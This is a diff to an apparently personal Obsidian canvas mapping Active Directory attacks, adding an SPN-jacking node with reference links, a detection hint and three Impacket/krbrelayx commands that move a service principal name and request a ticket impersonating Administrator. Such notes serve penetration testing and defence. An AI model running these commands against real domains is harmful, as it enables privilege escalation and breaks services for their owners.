@@ -17,7 +17,10 @@
 		{"id":"ecd06ada3a41de74","type":"text","text":"# KERBEROS DELEGATION ABUSE","x":-600,"y":1510,"width":548,"height":80,"color":"#32a5ff"},
 		{"id":"8410fbf64d1d61a2","type":"file","file":"ATTACKS/LATERAL MOVE.canvas","x":3360,"y":562,"width":920,"height":600,"color":"6"},
 		{"id":"5a5a89667079978a","type":"file","file":"ATTACKS/GOT DOMAIN ADMIN ACCESS.canvas","x":3360,"y":1680,"width":920,"height":600,"color":"1"},
-		{"id":"05a2dfea3437bb53","type":"file","file":"INTERACTIVE-MAP.canvas","x":-1840,"y":1000,"width":920,"height":600}
+		{"id":"05a2dfea3437bb53","type":"file","file":"INTERACTIVE-MAP.canvas","x":-1840,"y":1000,"width":920,"height":600},
+		{"id":"66d34d862251fd10","type":"group","x":-1920,"y":3840,"width":3380,"height":1216,"label":"NEW 2025-2026","color":"5"},
+		{"id":"a33d15a484ae0e04","type":"text","text":"# SPN-jacking\n\n>[!info] Theory\n>- https://www.thehacker.recipes/ad/movement/kerberos/spn-jacking\n\n>[!example] Tools\n>- [krbrelayx](https://github.com/dirkjanm/krbrelayx)\n>- [Impacket](https://github.com/fortra/impacket)\n\n>[!warning] Removing an SPN breaks the service until you put it back.\n\n```shell\n# Move the SPN targeted by a constrained delegation from serverB to serverC\n⚪ addspn.py --clear -t \"${target_computer}$\" -u \"$domain\\\\$user\" -p \"$password\" \"$dc_fqdn\"\n⚪ addspn.py -t \"${second_computer}$\" --spn \"$constrained_spn\" -u \"$domain\\\\$user\" -p \"$password\" \"$dc_fqdn\"\n🟣 getST.py -spn \"$constrained_spn\" -impersonate Administrator \"$domain/${computer_name}\\$:$computer_password\" -altservice \"$alt_service\"\n```\n\n>[!tip] Detection\n>- servicePrincipalName changes (event 5136)\n\n*Added 2026-12-23, not yet tested in a lab*","x":-1880,"y":4040,"width":1000,"height":696},
+		{"id":"f9056eea17f71493","type":"text","text":"# PASS THE TICKET (TGS)","x":-1580,"y":4816,"width":400,"height":80,"color":"4"}
 	],
 	"edges":[
 		{"id":"6d2097827b27abc6","fromNode":"5f0cce37b9d177ce","fromSide":"right","toNode":"403b619ce08bb4e3","toSide":"left"},
@@ -32,6 +35,7 @@
 		{"id":"6d28b39bd5d8d851","fromNode":"0fca99ee91fbb45a","fromSide":"right","toNode":"ea3271ca4953fd5c","toSide":"left"},
 		{"id":"93e8d0419f8b9515","fromNode":"00a802658a3e1eb6","fromSide":"right","toNode":"f0b8abf03708004d","toSide":"left"},
 		{"id":"976f377368f1418d","fromNode":"403b619ce08bb4e3","fromSide":"right","toNode":"5a5a89667079978a","toSide":"left","color":"1"},
-		{"id":"b46face16b938fa0","fromNode":"403b619ce08bb4e3","fromSide":"right","toNode":"8410fbf64d1d61a2","toSide":"left","color":"6"}
+		{"id":"b46face16b938fa0","fromNode":"403b619ce08bb4e3","fromSide":"right","toNode":"8410fbf64d1d61a2","toSide":"left","color":"6"},
+		{"id":"9dec369f6e396b8d","fromNode":"a33d15a484ae0e04","fromSide":"bottom","toNode":"f9056eea17f71493","toSide":"top"}
 	]
 }
